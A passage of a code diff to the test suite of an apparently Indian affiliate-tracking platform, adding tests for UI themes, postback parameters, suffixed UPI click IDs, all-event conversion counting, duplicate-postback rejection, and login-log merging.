@@ -3167,14 +3167,14 @@ test('subdomain defaults to crosmo.crosx.in and setting referralPayout > 0 auto-
   assert.equal(updated?.advancedOptions?.referralFeaturesEnabled, true);
 });
 
-test('TEMPLATE_UI_THEMES defines 4 distinct ordered UI themes (1st Aurora Glass, 2nd Editorial Studio, 3rd Cobalt FinTech, 4th Obsidian Neon) and safely normalizes legacy types', async () => {
+test('TEMPLATE_UI_THEMES defines 6 distinct ordered UI themes (including #5 Midnight Beam and #6 Violet Prism) and safely normalizes legacy types', async () => {
   const {
     TEMPLATE_UI_THEMES,
     resolveTemplateUiTheme,
     normalizeTemplateTypeValue,
   } = await import('./crosx-logic');
 
-  assert.equal(TEMPLATE_UI_THEMES.length, 4);
+  assert.equal(TEMPLATE_UI_THEMES.length, 6);
   assert.deepEqual(
     TEMPLATE_UI_THEMES.map((t) => ({ order: t.order, id: t.id, value: t.value })),
     [
@@ -3182,15 +3182,21 @@ test('TEMPLATE_UI_THEMES defines 4 distinct ordered UI themes (1st Aurora Glass,
       { order: 2, id: 'editorial_studio', value: 'Editorial Studio' },
       { order: 3, id: 'cobalt_fintech', value: 'Cobalt FinTech' },
       { order: 4, id: 'obsidian_neon', value: 'Obsidian Neon' },
+      { order: 5, id: 'midnight_beam', value: 'Midnight Beam' },
+      { order: 6, id: 'violet_prism', value: 'Violet Prism' },
     ]
   );
 
-  // Exact resolution for all 4 themes
+  // Exact resolution for all 6 themes
   assert.equal(resolveTemplateUiTheme('Aurora Glass').id, 'aurora_glass');
   assert.equal(resolveTemplateUiTheme('Editorial Studio').id, 'editorial_studio');
   assert.equal(resolveTemplateUiTheme('Cobalt FinTech').id, 'cobalt_fintech');
   assert.equal(resolveTemplateUiTheme('Obsidian Neon').id, 'obsidian_neon');
+  assert.equal(resolveTemplateUiTheme('Midnight Beam').id, 'midnight_beam');
+  assert.equal(resolveTemplateUiTheme('Violet Prism').id, 'violet_prism');
   assert.equal(resolveTemplateUiTheme('Obsidian Neon').isDark, true);
+  assert.equal(resolveTemplateUiTheme('Midnight Beam').isDark, true);
+  assert.equal(resolveTemplateUiTheme('Violet Prism').isDark, true);
   assert.equal(resolveTemplateUiTheme('Editorial Studio').isDark, false);
 
   // Legacy template types safely map to 1st design (Aurora Glass)
@@ -3200,6 +3206,8 @@ test('TEMPLATE_UI_THEMES defines 4 distinct ordered UI themes (1st Aurora Glass,
   assert.equal(resolveTemplateUiTheme(undefined).id, 'aurora_glass');
   assert.equal(normalizeTemplateTypeValue('Lead Capture'), 'Aurora Glass');
   assert.equal(normalizeTemplateTypeValue('Cobalt FinTech'), 'Cobalt FinTech');
+  assert.equal(normalizeTemplateTypeValue('Midnight Beam'), 'Midnight Beam');
+  assert.equal(normalizeTemplateTypeValue('Violet Prism'), 'Violet Prism');
 
   // Verify backend engine persists chosen Template Type without resetting to Lead Capture
   const { createEmptyBackendStore, applyBackendStoreAction } = await import(
@@ -4325,13 +4333,18 @@ test('Global Postback config uses click_id={click_id}&sub_id={sub1} (no sig) and
   const { buildAdvertiserRedirectUrl } = await import('./crosx-logic.ts');
 
   assert.equal(INITIAL_POSTBACK_CONFIG.url.includes('sig='), false);
+  assert.equal(INITIAL_POSTBACK_CONFIG.url.includes('payout='), false);
   assert.equal(INITIAL_POSTBACK_CONFIG.url.includes('click_id={click_id}'), true);
   assert.equal(INITIAL_POSTBACK_CONFIG.url.includes('sub_id={sub1}'), true);
   assert.equal(
     INITIAL_POSTBACK_CONFIG.parameters.some((p) => p.key.toLowerCase() === 'sig'),
     false
   );
-  assert.equal(INITIAL_POSTBACK_CONFIG.parameters.length, 11);
+  assert.equal(
+    INITIAL_POSTBACK_CONFIG.parameters.some((p) => p.key.toLowerCase() === 'payout'),
+    false
+  );
+  assert.equal(INITIAL_POSTBACK_CONFIG.parameters.length, 10);
   assert.equal(
     INITIAL_POSTBACK_CONFIG.parameters.find((p) => p.key === 'click_id')?.macro,
     '{click_id}'
@@ -4452,7 +4465,7 @@ test('Non-payable funnel events (e.g. complete_install) do NOT credit Revenue, P
     conversions: store.conversions,
   });
   assert.equal(kpisAfterInstall.totalRevenue, 0);
-  assert.equal(kpisAfterInstall.totalConversions, 0);
+  assert.equal(kpisAfterInstall.totalConversions, 1);
   assert.equal(kpisAfterInstall.epc, 0);
 
   // Now the actual payable event arrives
@@ -4483,7 +4496,7 @@ test('Non-payable funnel events (e.g. complete_install) do NOT credit Revenue, P
     store.submissions,
     store.conversions
   );
-  assert.equal(reconciled[0].conversions, 1);
+  assert.equal(reconciled[0].conversions, 2);
   assert.equal(reconciled[0].revenue, 40);
   assert.equal(reconciled[0].payoutTotal, 20);
 
@@ -4492,7 +4505,7 @@ test('Non-payable funnel events (e.g. complete_install) do NOT credit Revenue, P
     conversions: store.conversions,
   });
   assert.equal(kpisAfterPayable.totalRevenue, 40);
-  assert.equal(kpisAfterPayable.totalConversions, 1);
+  assert.equal(kpisAfterPayable.totalConversions, 2);
   assert.equal(kpisAfterPayable.epc, 40);
 });
 
@@ -5164,7 +5177,8 @@ test('Any safe event (Install, Registration, or random custom event) tracks with
     new Set(['App_installed', 'Registration', 'random_video_kyc_step_99'])
   );
   assert.equal(filterConfirmedConversionLedger(store.conversions).length, 0);
-  assert.equal(store.campaigns[0].conversions, 0);
+  // All 3 delivered non-rejected events count as 3 conversions while Revenue & Payout stay ₹0
+  assert.equal(store.campaigns[0].conversions, 3);
   assert.equal(store.campaigns[0].revenue, 0);
   assert.equal(store.campaigns[0].payoutTotal, 0);
 
@@ -5253,5 +5267,968 @@ test('Any safe event (Install, Registration, or random custom event) tracks with
   assert.equal(autoTsLogs.length, 4);
   assert.equal(wafBlockedLogs.length, 1);
 });
+
+test('Hybrid Suffix multi-submission (UserUPI__1, UserUPI__2), Referrer UPI in sub1, Total Leads KPI, and strict Campaign Payout override', async () => {
+  const {
+    createEmptyBackendStore,
+    applyBackendStoreAction,
+    processTrackingSubmissionIntake,
+    processTrackingPostbackIngestion,
+  } = await import('./backend-tracking-engine.ts');
+  const {
+    DEFAULT_ADVANCED_OPTIONS,
+    calculateDashboardKPIs,
+    evaluateUniversalCampaignTracker,
+    matchCrmRowsAgainstReports,
+    parseCompositeClickId,
+  } = await import('./crosx-logic.ts');
+
+  const store = createEmptyBackendStore();
+  await applyBackendStoreAction(
+    'add_campaign',
+    {
+      id: 'CMP-HYBRID-1',
+      offerId: 'OFR-HYBRID-1',
+      name: 'Upstox Hybrid Offer',
+      brand: 'Upstox',
+      category: 'Demat',
+      description: 'Multi-IP CPR offer with lead & payable events',
+      status: 'active',
+      startDate: '2026-01-01',
+      endDate: '2026-12-31',
+      totalCap: 5000,
+      unlimitedCap: false,
+      logoAsset: null,
+      trackingMethod: 'S2S',
+      trackingUrl: 'https://advertiser.example/click?oid=101&c={c}&x={x}',
+      clickTrackingEnabled: true,
+      conversionTrackingEnabled: true,
+      attributionWindowDays: 30,
+      attributionModel: 'last_touch',
+      conversionEvents: [
+        {
+          id: 'evt_install',
+          name: 'App Installed',
+          identifier: 'App_installed',
+          description: 'Lead event',
+          active: true,
+          payoutMappingInr: 0,
+        },
+        {
+          id: 'evt_activated',
+          name: 'Account Activated',
+          identifier: 'Account_Activated',
+          description: 'Payable event',
+          active: true,
+          payoutMappingInr: 120,
+        },
+      ],
+      eventAlerts: [],
+      templateId: 'TPL-MIDNIGHT',
+      payoutType: 'CPA',
+      advertiserPayout: 300,
+      payoutAmount: 120,
+      referralPayout: 40,
+      currency: 'INR',
+      exchangeRateToInr: 1,
+      payableEventId: 'Account_Activated',
+      leadEventId: 'App_installed',
+      conversionCondition: 'Account Activated',
+      dailyCap: 500,
+      advancedOptions: {
+        ...DEFAULT_ADVANCED_OPTIONS,
+        referralFeaturesEnabled: true,
+        referralLinkedEventId: 'Account_Activated',
+      },
+      clicks: 0,
+      conversions: 0,
+      revenue: 0,
+      payoutTotal: 0,
+      createdAt: '2026-12-15',
+    },
+    store
+  );
+
+  // Register a partner referral tracker so server-side resolution maps REF-PARTNER-9 -> partner.ref@ybl
+  store.trackers.push({
+    id: 'TRK-REF-9',
+    name: 'Partner Ref Split',
+    campaignId: 'CMP-HYBRID-1',
+    offerId: 'OFR-HYBRID-1',
+    campaignName: 'Upstox Hybrid Offer',
+    trackingMethod: 'S2S',
+    partnerSource: 'Referral Split',
+    primarySubIdParam: 'sub1',
+    secondarySubIds: [],
+    trackingUrl: 'https://advertiser.example/click?oid=101&c={c}&x={x}',
+    postbackCallbackUrl: `crosx-refsplit://${encodeURIComponent(
+      JSON.stringify({
+        shortCode: 'REF-PARTNER-9',
+        referralId: 'REF-PARTNER-9',
+        referrerUpi: 'partner.ref@ybl',
+      })
+    )}`,
+    status: 'active',
+    clicks: 0,
+    conversions: 0,
+    referralConversions: 0,
+    avgLatencyMs: 12,
+    trackedPayoutInr: 0,
+    lastPingAt: '2026-12-15T10:00:00Z',
+    createdAt: '2026-12-15',
+  });
+
+  // 1. First submission from IP-A -> allocates amal@ptsbi__1 and resolves Referrer UPI into sub1 (x)
+  const sub1 = await processTrackingSubmissionIntake(
+    {
+      campaignId: 'CMP-HYBRID-1',
+      userName: 'Amal',
+      upiId: 'Amal@ptsbi',
+      subId: 'REF-PARTNER-9',
+      referralId: 'REF-PARTNER-9',
+      ipAddress: '103.21.58.11',
+      userAgent: 'CrosX-Test/2.0',
+    },
+    store
+  );
+  assert.equal(sub1.ok, true);
+  assert.equal(sub1.clickId, 'amal@ptsbi__1');
+  assert.equal(sub1.subId, 'partner.ref@ybl');
+  assert.equal(
+    sub1.redirectUrl,
+    'https://advertiser.example/click?oid=101&c=amal%40ptsbi__1&x=partner.ref%40ybl'
+  );
+
+  // 2. Accidental double-click with SAME UPI + SAME IP -> deduplicated back to amal@ptsbi__1
+  const sub1Dup = await processTrackingSubmissionIntake(
+    {
+      campaignId: 'CMP-HYBRID-1',
+      userName: 'Amal',
+      upiId: 'Amal@ptsbi',
+      subId: 'REF-PARTNER-9',
+      referralId: 'REF-PARTNER-9',
+      ipAddress: '103.21.58.11',
+      userAgent: 'CrosX-Test/2.0',
+    },
+    store
+  );
+  assert.equal(sub1Dup.ok, true);
+  assert.equal(sub1Dup.clickId, 'amal@ptsbi__1');
+  assert.equal(sub1Dup.submission?.id, sub1.submission?.id);
+  assert.equal(store.submissions.length, 1);
+
+  // 3. Second legitimate CPR submission with SAME UPI + NEW IP -> allocates amal@ptsbi__2
+  const sub2 = await processTrackingSubmissionIntake(
+    {
+      campaignId: 'CMP-HYBRID-1',
+      userName: 'Amal',
+      upiId: 'Amal@ptsbi',
+      subId: 'REF-PARTNER-9',
+      referralId: 'REF-PARTNER-9',
+      ipAddress: '49.36.112.88',
+      userAgent: 'CrosX-Test/2.0',
+    },
+    store
+  );
+  assert.equal(sub2.ok, true);
+  assert.equal(sub2.clickId, 'amal@ptsbi__2');
+  assert.notEqual(sub2.submission?.id, sub1.submission?.id);
+  assert.equal(store.submissions.length, 2);
+  assert.deepEqual(parseCompositeClickId('amal@ptsbi__2'), {
+    raw: 'amal@ptsbi__2',
+    baseUpi: 'amal@ptsbi',
+    suffix: '2',
+    sequence: 2,
+    isComposite: true,
+  });
+
+  // 4. Lead event (App_installed) on amal@ptsbi__1 -> increments Total Leads ONLY (Revenue ₹0, Conversions 0)
+  const leadRes = await processTrackingPostbackIngestion(
+    {
+      protocol: 'GET',
+      mode: 'production',
+      clickId: 'amal@ptsbi__1',
+      subId: 'partner.ref@ybl',
+      offerId: 'OFR-HYBRID-1',
+      event: 'App_installed',
+      payout: 9999, // bogus advertiser payout macro MUST be ignored
+      txnId: 'TXN-HYBRID-LEAD-1',
+      ip: '45.64.222.10',
+    },
+    store
+  );
+  assert.equal(leadRes.ok, true);
+  assert.equal(leadRes.statusCode, 200);
+  assert.equal(leadRes.conversion?.isPayableEvent, false);
+  assert.equal(leadRes.conversion?.revenue, 0);
+  assert.equal(leadRes.conversion?.payout, 0);
+
+  const kpisAfterLead = calculateDashboardKPIs(
+    store.campaigns,
+    store.settings.exchangeRates,
+    {
+      submissions: store.submissions,
+      conversions: store.conversions,
+    }
+  );
+  assert.equal(kpisAfterLead.totalLeads, 1);
+  assert.equal(kpisAfterLead.totalConversions, 1);
+  assert.equal(kpisAfterLead.totalRevenue, 0);
+
+  // 5. Payable conversion on amal@ptsbi__1 with bogus &payout=9999 -> Revenue strictly uses Campaign's ₹300!
+  const conv1 = await processTrackingPostbackIngestion(
+    {
+      protocol: 'GET',
+      mode: 'production',
+      clickId: 'amal@ptsbi__1',
+      subId: 'partner.ref@ybl',
+      offerId: 'OFR-HYBRID-1',
+      event: 'Account_Activated',
+      payout: 9999, // MUST be ignored in favor of Campaign advertiserPayout (₹300)
+      txnId: 'TXN-HYBRID-PAY-1',
+      ip: '45.64.222.10',
+    },
+    store
+  );
+  assert.equal(conv1.ok, true);
+  assert.equal(conv1.statusCode, 200);
+  assert.equal(conv1.conversion?.revenue, 300);
+  assert.equal(conv1.conversion?.payout, 120);
+  assert.equal(conv1.matchedSubmissionId, sub1.submission?.id);
+  assert.equal(conv1.evaluation.normalizedEvent.clientSuppliedPayoutIgnored, true);
+
+  // 6. Payable conversion on amal@ptsbi__2 -> succeeds independently & binds 1:1 to sub2!
+  const conv2 = await processTrackingPostbackIngestion(
+    {
+      protocol: 'GET',
+      mode: 'production',
+      clickId: 'amal@ptsbi__2',
+      subId: 'partner.ref@ybl',
+      offerId: 'OFR-HYBRID-1',
+      event: 'Account_Activated',
+      payout: 1, // bogus low advertiser payout macro MUST also be ignored -> strictly ₹300
+      txnId: 'TXN-HYBRID-PAY-2',
+      ip: '45.64.222.10',
+    },
+    store
+  );
+  assert.equal(conv2.ok, true);
+  assert.equal(conv2.statusCode, 200);
+  assert.equal(conv2.conversion?.revenue, 300);
+  assert.equal(conv2.conversion?.payout, 120);
+  assert.equal(conv2.matchedSubmissionId, sub2.submission?.id);
+
+  // 7. Replaying Account_Activated on amal@ptsbi__1 is blocked as 409 duplicate
+  const dupPay = await processTrackingPostbackIngestion(
+    {
+      protocol: 'GET',
+      mode: 'production',
+      clickId: 'amal@ptsbi__1',
+      subId: 'partner.ref@ybl',
+      offerId: 'OFR-HYBRID-1',
+      event: 'Account_Activated',
+      txnId: 'TXN-HYBRID-PAY-1-DUP',
+      ip: '45.64.222.10',
+    },
+    store
+  );
+  assert.equal(dupPay.ok, false);
+  assert.equal(dupPay.statusCode, 409);
+
+  // 8. Final Dashboard KPIs: Total Leads = 1, Total Conversions = 3 (1 Install + 2 Activations), Total Revenue = ₹600 (strictly 2 x ₹300 payable)
+  const kpisFinal = calculateDashboardKPIs(
+    store.campaigns,
+    store.settings.exchangeRates,
+    {
+      submissions: store.submissions,
+      conversions: store.conversions,
+    }
+  );
+  assert.equal(kpisFinal.totalLeads, 1);
+  assert.equal(kpisFinal.totalConversions, 3);
+  assert.equal(kpisFinal.totalRevenue, 600);
+
+  // 9. TrackerX lookup by plain base UPI ('Amal@ptsbi') cleanly resolves suffixed submissions/conversions
+  const trackerResult = evaluateUniversalCampaignTracker(
+    {
+      campaignIdOrOfferId: 'CMP-HYBRID-1',
+      rawUpiId: 'Amal@ptsbi',
+    },
+    {
+      campaigns: store.campaigns,
+      submissions: store.submissions,
+      conversions: store.conversions,
+      payments: store.payments,
+    }
+  );
+  assert.equal(trackerResult.ok, true);
+  assert.equal(
+    trackerResult.currentEventStatus,
+    'Conversion Tracked · Payment Eligible'
+  );
+  assert.equal(trackerResult.applicablePayoutInr, 120);
+
+  // 10. Offline CRM matching handles suffixed click_id (amal@ptsbi__3) and uses campaign's ₹300 revenue
+  const sub3 = await processTrackingSubmissionIntake(
+    {
+      campaignId: 'CMP-HYBRID-1',
+      userName: 'Amal',
+      upiId: 'Amal@ptsbi',
+      subId: 'REF-PARTNER-9',
+      referralId: 'REF-PARTNER-9',
+      ipAddress: '106.51.72.201',
+      userAgent: 'CrosX-Test/2.0',
+    },
+    store
+  );
+  assert.equal(sub3.clickId, 'amal@ptsbi__3');
+
+  const crmMatch = matchCrmRowsAgainstReports(
+    [
+      {
+        rowNumber: 2,
+        upiOrClickId: 'amal@ptsbi__3',
+        submissionId: '',
+        subId: 'partner.ref@ybl',
+        mobile: '',
+        email: '',
+        fullName: 'Amal',
+        campaignHint: 'Upstox Hybrid Offer',
+        event: 'Account_Activated',
+        payout: 7777, // should be ignored in favor of Campaign's ₹300 advertiser payout
+        status: 'approved',
+        txnId: 'TXN-CRM-HYBRID-3',
+        timestamp: '2026-12-15T12:00:00Z',
+        rawRecord: { click_id: 'amal@ptsbi__3', campaign: 'Upstox Hybrid Offer' },
+      },
+    ],
+    {
+      campaigns: store.campaigns,
+      submissions: store.submissions,
+      conversions: store.conversions,
+      referrals: store.referrals,
+    }
+  );
+  assert.equal(crmMatch.readyToConvertCount, 1);
+  assert.equal(crmMatch.rows[0].submissionId, sub3.submission?.id);
+  assert.equal(crmMatch.rows[0].userUpiId, 'amal@ptsbi');
+  assert.equal(crmMatch.rows[0].advertiserRevenueInr, 300);
+});
+
+test('All-Event Conversion Counting: Install + Register + Account Open + Trade = 4 Total Conversions while Revenue stays Payable-Only and Total Leads stays Lead-Event-Only', async () => {
+  const {
+    createEmptyBackendStore,
+    applyBackendStoreAction,
+    processTrackingSubmissionIntake,
+    processTrackingPostbackIngestion,
+  } = await import('./backend-tracking-engine.ts');
+  const {
+    DEFAULT_ADVANCED_OPTIONS,
+    calculateDashboardKPIs,
+    buildMonthlySubmissionConversionSeries,
+  } = await import('./crosx-logic.ts');
+
+  const store = createEmptyBackendStore();
+  await applyBackendStoreAction(
+    'add_campaign',
+    {
+      id: 'CMP-FOUR-EVT',
+      offerId: 'OFR-FOUR-EVT',
+      name: 'AngelOne 4-Step Funnel',
+      brand: 'AngelOne',
+      category: 'Demat',
+      description: 'Install, Register, Account Open, and First Trade',
+      status: 'active',
+      startDate: '2026-01-01',
+      endDate: '2026-12-31',
+      totalCap: 5000,
+      unlimitedCap: false,
+      logoAsset: null,
+      trackingMethod: 'S2S',
+      trackingUrl: 'https://advertiser.example/click?oid=404&c={c}&x={x}',
+      clickTrackingEnabled: true,
+      conversionTrackingEnabled: true,
+      attributionWindowDays: 30,
+      attributionModel: 'last_touch',
+      conversionEvents: [
+        { id: 'e1', name: 'Install', identifier: 'Install', description: 'App install', active: true, payoutMappingInr: 0 },
+        { id: 'e2', name: 'Register', identifier: 'Register', description: 'User registered', active: true, payoutMappingInr: 0 },
+        { id: 'e3', name: 'Account Open', identifier: 'Account_Open', description: 'Demat opened', active: true, payoutMappingInr: 0 },
+        { id: 'e4', name: 'Trade', identifier: 'Trade', description: 'First trade completed', active: true, payoutMappingInr: 200 },
+      ],
+      eventAlerts: [],
+      templateId: 'TPL-404',
+      payoutType: 'CPA',
+      advertiserPayout: 500,
+      payoutAmount: 200,
+      referralPayout: 50,
+      currency: 'INR',
+      exchangeRateToInr: 1,
+      payableEventId: 'Trade',
+      leadEventId: 'Register',
+      conversionCondition: 'Trade',
+      dailyCap: 500,
+      advancedOptions: {
+        ...DEFAULT_ADVANCED_OPTIONS,
+        referralFeaturesEnabled: true,
+        referralLinkedEventId: 'Trade',
+      },
+      clicks: 0,
+      conversions: 0,
+      revenue: 0,
+      payoutTotal: 0,
+      createdAt: '2026-12-15',
+    },
+    store
+  );
+
+  const sub = await processTrackingSubmissionIntake(
+    {
+      campaignId: 'CMP-FOUR-EVT',
+      userName: 'Rohan',
+      upiId: 'rohan@ptsbi',
+      subId: 'direct',
+      ipAddress: '103.21.58.77',
+      userAgent: 'CrosX-Test/2.0',
+    },
+    store
+  );
+  assert.equal(sub.ok, true);
+  const clickId = sub.clickId || undefined;
+
+  const events = ['Install', 'Register', 'Account_Open', 'Trade'] as const;
+  for (let i = 0; i < events.length; i++) {
+    const res = await processTrackingPostbackIngestion(
+      {
+        protocol: 'GET',
+        mode: 'production',
+        clickId,
+        offerId: 'OFR-FOUR-EVT',
+        event: events[i],
+        txnId: `TXN-FOUR-${i + 1}`,
+        ip: '45.64.222.15',
+      },
+      store
+    );
+    assert.equal(res.ok, true);
+    assert.equal(res.statusCode, 200);
+  }
+
+  // All 4 events received => Total Conversions = 4 (1 event = 1 conversion!)
+  // Lead Event = Register => Total Leads = 1
+  // Payable Event = Trade => Total Revenue = ₹500, Total Payout = ₹200
+  const kpis = calculateDashboardKPIs(store.campaigns, store.settings.exchangeRates, {
+    submissions: store.submissions,
+    conversions: store.conversions,
+  });
+  assert.equal(kpis.totalConversions, 4);
+  assert.equal(kpis.totalLeads, 1);
+  assert.equal(kpis.totalRevenue, 500);
+  assert.equal(kpis.totalPayout, 200);
+  assert.equal(store.campaigns[0].conversions, 4);
+  assert.equal(store.campaigns[0].revenue, 500);
+
+  // Overview monthly chart also counts all 4 events so chart matches Total Conversion card 1:1
+  const series = buildMonthlySubmissionConversionSeries(
+    store.submissions,
+    store.conversions,
+    'Monthly',
+    new Date(),
+    store.campaigns
+  );
+  const chartConvTotal = series.reduce((sum, pt) => sum + pt.conversions, 0);
+  assert.equal(chartConvTotal, 4);
+});
+
+test('mergeAuthActivityLogs deduplicates server + local login attempts and server telemetry persists & clears cleanly', async () => {
+  const { mergeAuthActivityLogs } = await import('./auth-rbac.ts');
+  const {
+    recordAuthLoginAttemptInRedis,
+    listAuthLoginAttemptsFromRedis,
+    clearAuthTelemetryInRedis,
+    getAuthLogsClearedAtFromRedis,
+  } = await import('./session-server.ts');
+
+  const now = new Date('2026-12-15T18:00:00.000Z').toISOString();
+  const plus2s = new Date('2026-12-15T18:00:02.000Z').toISOString();
+  const earlier = new Date('2026-12-15T17:45:00.000Z').toISOString();
+
+  const serverAttempt = {
+    id: '550e8400-e29b-41d4-a716-446655440000',
+    email: 'amal@crosx.in',
+    actorName: 'Amal (Super Administrator)',
+    status: 'success' as const,
+    authMethod: 'password_vault' as const,
+    deviceIdentifier: 'Android 14 · Chrome 131 · DEV-CX-4411',
+    deviceType: 'Mobile' as const,
+    ipAddress: '103.42.88.19',
+    location: 'CrosX Verified',
+    failureReason: null,
+    timestamp: now,
+  };
+
+  const duplicateClientPlaceholder = {
+    id: 'AUTH-9912',
+    email: 'amal@crosx.in',
+    actorName: 'Amal (Super Administrator)',
+    status: 'success' as const,
+    authMethod: 'password_vault' as const,
+    deviceIdentifier: 'Android 14 · Chrome 131 · DEV-CX-4411',
+    deviceType: 'Mobile' as const,
+    ipAddress: 'CrosX Edge',
+    location: 'crosmo.crosx.in',
+    failureReason: null,
+    timestamp: plus2s,
+  };
+
+  const failedAttempt = {
+    id: '550e8400-e29b-41d4-a716-446655440001',
+    email: 'amal@crosx.in',
+    actorName: 'amal (Unverified)',
+    status: 'failed' as const,
+    authMethod: 'password_vault' as const,
+    deviceIdentifier: 'Windows 11 · Chrome 131 · DEV-CX-8201',
+    deviceType: 'Desktop' as const,
+    ipAddress: '103.42.88.19',
+    location: 'CrosX Edge',
+    failureReason: 'Invalid login credentials',
+    timestamp: earlier,
+  };
+
+  // Client placeholder + server attempt within 15s collapse into 1 entry preferring real server IP
+  const merged = mergeAuthActivityLogs(
+    [duplicateClientPlaceholder],
+    [serverAttempt, failedAttempt],
+    20
+  );
+  assert.equal(merged.length, 2);
+  assert.equal(merged[0].ipAddress, '103.42.88.19');
+  assert.equal(merged[0].status, 'success');
+  assert.equal(merged[1].status, 'failed');
+
+  // Empty server array merged with local attempts preserves local attempts instead of wiping them
+  const preservedLocal = mergeAuthActivityLogs([], [serverAttempt], 20);
+  assert.equal(preservedLocal.length, 1);
+  assert.equal(preservedLocal[0].id, serverAttempt.id);
+
+  // Server ring-buffer + Redis persistence records & returns attempts, and clearAuthTelemetryInRedis empties them
+  await clearAuthTelemetryInRedis();
+  await recordAuthLoginAttemptInRedis(failedAttempt);
+  await recordAuthLoginAttemptInRedis(serverAttempt);
+
+  const stored = await listAuthLoginAttemptsFromRedis(10);
+  assert.equal(stored.length, 2);
+  assert.equal(stored[0].id, serverAttempt.id);
+  assert.equal(stored[1].id, failedAttempt.id);
+
+  const clearedCount = await clearAuthTelemetryInRedis();
+  assert.ok(clearedCount >= 2);
+  const afterClear = await listAuthLoginAttemptsFromRedis(10);
+  assert.equal(afterClear.length, 0);
+  const clearedAt = await getAuthLogsClearedAtFromRedis();
+  assert.ok(typeof clearedAt === 'string' && clearedAt.length > 0);
+});
+
+test('DSA optimizations preserve exact results across revenue summary, scatter series, facet filtering, and large timestamp datasets', async () => {
+  const {
+    calculateRevenueSummaryMetrics,
+    buildMonthlyCategoryRevenueScatter,
+    buildMonthlySubmissionConversionSeries,
+    filterRecordsByQueryAndFacets,
+    DEFAULT_EXCHANGE_RATES_TO_INR,
+    DEFAULT_ADVANCED_OPTIONS,
+  } = await import('./crosx-logic.ts');
+
+  const baseCampaigns = [
+    {
+      id: 'CMP-DSA-1',
+      offerId: 'OFR-DSA-1',
+      name: 'Fintech Alpha',
+      brand: 'Alpha',
+      category: 'Fintech',
+      description: 'Alpha',
+      status: 'active' as const,
+      startDate: '2026-01-01',
+      endDate: '2026-12-31',
+      totalCap: 1000,
+      unlimitedCap: false,
+      trackingMethod: 'S2S' as const,
+      trackingUrl: 'https://example.com',
+      clickTrackingEnabled: true,
+      conversionTrackingEnabled: true,
+      attributionWindowDays: 30,
+      attributionModel: 'last_touch' as const,
+      conversionEvents: [],
+      eventAlerts: [],
+      templateId: 'TPL-1',
+      payoutType: 'CPA' as const,
+      advertiserPayout: 1000,
+      payoutAmount: 400,
+      referralPayout: 100,
+      currency: 'INR' as const,
+      exchangeRateToInr: 1,
+      payableEventId: 'trade',
+      conversionCondition: 'Trade',
+      dailyCap: 1000,
+      advancedOptions: { ...DEFAULT_ADVANCED_OPTIONS },
+      clicks: 10,
+      conversions: 0,
+      revenue: 0,
+      payoutTotal: 0,
+      createdAt: '2026-01-01',
+    },
+    {
+      id: 'CMP-DSA-2',
+      offerId: 'OFR-DSA-2',
+      name: 'Credit Beta',
+      brand: 'Beta',
+      category: 'Credit Cards',
+      description: 'Beta',
+      status: 'active' as const,
+      startDate: '2026-01-01',
+      endDate: '2026-12-31',
+      totalCap: 1000,
+      unlimitedCap: false,
+      trackingMethod: 'S2S' as const,
+      trackingUrl: 'https://example.com',
+      clickTrackingEnabled: true,
+      conversionTrackingEnabled: true,
+      attributionWindowDays: 30,
+      attributionModel: 'last_touch' as const,
+      conversionEvents: [],
+      eventAlerts: [],
+      templateId: 'TPL-1',
+      payoutType: 'CPA' as const,
+      advertiserPayout: 10,
+      payoutAmount: 4,
+      referralPayout: 1,
+      currency: 'USD' as const,
+      exchangeRateToInr: 85,
+      payableEventId: 'approved',
+      conversionCondition: 'Approved',
+      dailyCap: 1000,
+      advancedOptions: { ...DEFAULT_ADVANCED_OPTIONS },
+      clicks: 10,
+      conversions: 0,
+      revenue: 0,
+      payoutTotal: 0,
+      createdAt: '2026-01-01',
+    },
+  ];
+
+  const convs = [
+    {
+      id: 'CV-1',
+      conversionId: 'CV-1',
+      clickId: 'c1',
+      campaignId: 'CMP-DSA-1',
+      offerId: 'OFR-DSA-1',
+      campaignName: 'Fintech Alpha',
+      source: 's',
+      subId: 'sub',
+      eventType: 'install',
+      isPayableEvent: false,
+      payout: 0,
+      revenue: 0,
+      status: 'approved' as const,
+      trackingStatus: 'delivered' as const,
+      ipAddress: '1.1.1.1',
+      timestamp: '2026-03-10T10:00:00.000Z',
+    },
+    {
+      id: 'CV-2',
+      conversionId: 'CV-2',
+      clickId: 'c2',
+      campaignId: 'CMP-DSA-1',
+      offerId: 'OFR-DSA-1',
+      campaignName: 'Fintech Alpha',
+      source: 's',
+      subId: 'sub',
+      eventType: 'trade',
+      isPayableEvent: true,
+      payout: 400,
+      revenue: 1000,
+      status: 'approved' as const,
+      trackingStatus: 'delivered' as const,
+      ipAddress: '1.1.1.2',
+      timestamp: '2026-03-12T10:00:00.000Z',
+    },
+    {
+      id: 'CV-3',
+      conversionId: 'CV-3',
+      clickId: 'c3',
+      campaignId: 'CMP-DSA-2',
+      offerId: 'OFR-DSA-2',
+      campaignName: 'Credit Beta',
+      source: 's',
+      subId: 'sub',
+      eventType: 'approved',
+      isPayableEvent: true,
+      payout: 4,
+      revenue: 10,
+      sourceCurrency: 'USD' as const,
+      exchangeRateToInr: 85,
+      status: 'approved' as const,
+      trackingStatus: 'delivered' as const,
+      ipAddress: '1.1.1.3',
+      timestamp: '2026-03-15T10:00:00.000Z',
+    },
+    {
+      id: 'CV-4',
+      conversionId: 'CV-4',
+      clickId: 'c4',
+      campaignId: 'CMP-DSA-1',
+      offerId: 'OFR-DSA-1',
+      campaignName: 'Fintech Alpha',
+      source: 's',
+      subId: 'sub',
+      eventType: 'trade',
+      isPayableEvent: true,
+      payout: 400,
+      revenue: 1000,
+      status: 'chargeback' as const,
+      trackingStatus: 'delivered' as const,
+      ipAddress: '1.1.1.4',
+      timestamp: '2026-03-16T10:00:00.000Z',
+    },
+  ];
+
+  // 1. Single-pass scatter series includes both revenueInr and per-month/total conversions (including non-payable milestones, excluding chargeback)
+  const scatter = buildMonthlyCategoryRevenueScatter(
+    baseCampaigns,
+    convs,
+    DEFAULT_EXCHANGE_RATES_TO_INR
+  );
+  const fintechSeries = scatter.find((s) => s.category === 'Fintech');
+  const creditSeries = scatter.find((s) => s.category === 'Credit Cards');
+  assert.ok(fintechSeries && creditSeries);
+  assert.equal(fintechSeries.totalRevenueInr, 1000);
+  assert.equal(fintechSeries.totalConversions, 2); // install + trade (excludes chargeback)
+  assert.equal(fintechSeries.points[2].conversions, 2); // March (index 2)
+  assert.equal(creditSeries.totalRevenueInr, 850); // $10 * 85
+  assert.equal(creditSeries.totalConversions, 1);
+
